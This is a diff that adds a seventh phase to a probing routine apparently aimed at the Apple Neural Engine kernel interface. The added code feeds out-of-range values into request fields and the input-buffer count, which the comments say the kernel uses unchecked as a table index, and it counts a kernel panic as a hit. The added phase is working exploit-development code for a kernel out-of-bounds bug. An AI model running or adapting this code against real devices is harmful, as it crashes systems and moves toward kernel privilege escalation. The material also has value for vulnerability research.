@@ -3979,6 +3979,73 @@ static void ane_req_probe(void)
         usleep(80000);
     }
     sum_line("anereq: phase5/6 done sent=%d", sent);
+
+    // Phase 7: idx-sweep. Kernel parse func 0x8c7651c reads reqctx+0x18
+    // and uses it UNCHECKED as index into db_obj+0x72770 desc table
+    // (128 entries x 0xc08). reqctx+0x18 is fed by a user request field;
+    // sweep every scalar candidate with values >=0x80 (OOB range).
+    // total_InputBuffers alone = V tests the count-field-as-index path
+    // (arrays left minimal -> if kernel indexes before validating, OOB).
+    {
+        static const uint32_t ivals[] = { 0x80, 0x88, 0x90, 0xa0, 0xc0, 0xff };
+        // field offsets into ANEReqArgs to mutate
+        struct { uint32_t off; int wide; const char *nm; } cand[] = {
+            { 0x10, 0, "procId" },   // procedureId u32
+            { 0x14, 0, "f14" },      // field_14 u32
+            { 0x18, 1, "f18" },      // field_18 u64
+            { 0x20, 1, "f20" },      // field_20 u64
+            { 0x28, 0, "totIn" },    // total_InputBuffers (raw count)
+            { 0x528,0, "totOut" },   // total_OutputBuffers
+        };
+        for (unsigned ci = 0; ci < sizeof(cand)/sizeof(cand[0]); ci++) {
+            for (unsigned vi = 0; vi < sizeof(ivals)/sizeof(ivals[0]); vi++) {
+                memset(rq, 0, sizeof(*rq));
+                rq->programHandle = ph;
+                rq->total_OutputBuffers = 1;
+                rq->outputBufferSurfaceId[0] = surfIDs[0];
+                rq->weightsBufferSurfaceId = wID;
+                rq->total_InputBuffers = 2;
+                rq->inputBufferSurfaceId[0] = surfIDs[0];
+                rq->inputBufferSurfaceId[1] = surfIDs[1];
+                rq->inputBufferSymbolIndex[0] = 0;
+                rq->inputBufferSymbolIndex[1] = 1;
+                uint32_t v = ivals[vi];
+                if (cand[ci].wide) {
+                    *(uint64_t *)((char *)rq + cand[ci].off) = v;
+                } else {
+                    *(uint32_t *)((char *)rq + cand[ci].off) = v;
+                }
+                // for totIn/totOut keep arrays consistent-ish: if we set the
+                // count huge but arrays are zeroed, surfaceId[0..] = 0 ->
+                // still a valid send shape; kernel may index first.
+                kern_return_t kr8 = IOConnectCallAsyncMethod(conn, 2, wake,
+                    NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+                log_line("[i] anereq: p7 %s=%#x kr=%#x sent=%d\n",
+                         cand[ci].nm, v, kr8, ++sent);
+                usleep(60000);
+            }
+        }
+        // raw-count path: total_InputBuffers = V with only first 2 entries
+        // real, rest surfaceId=0 -> tests whether count itself is the index
+        for (unsigned vi = 0; vi < sizeof(ivals)/sizeof(ivals[0]); vi++) {
+            uint32_t v = ivals[vi];
+            memset(rq, 0, sizeof(*rq));
+            rq->programHandle = ph;
+            rq->total_OutputBuffers = 1;
+            rq->outputBufferSurfaceId[0] = surfIDs[0];
+            rq->weightsBufferSurfaceId = wID;
+            rq->total_InputBuffers = v;
+            rq->inputBufferSurfaceId[0] = surfIDs[0];
+            rq->inputBufferSurfaceId[1] = surfIDs[1];
+            rq->inputBufferSymbolIndex[0] = 0;
+            rq->inputBufferSymbolIndex[1] = 1;
+            kern_return_t kr9 = IOConnectCallAsyncMethod(conn, 2, wake,
+                NULL, 0, NULL, 0, sin, sizeof(sin), NULL, NULL, NULL, NULL);
+            log_line("[i] anereq: p7 rawcnt=%#x kr=%#x sent=%d\n", v, kr9, ++sent);
+            usleep(60000);
+        }
+        sum_line("anereq: phase7 idxsweep done sent=%d - PANIC=hit", sent);
+    }
     free(rq);
     IOServiceClose(conn);
     log_line("[i] anereq: done\n");
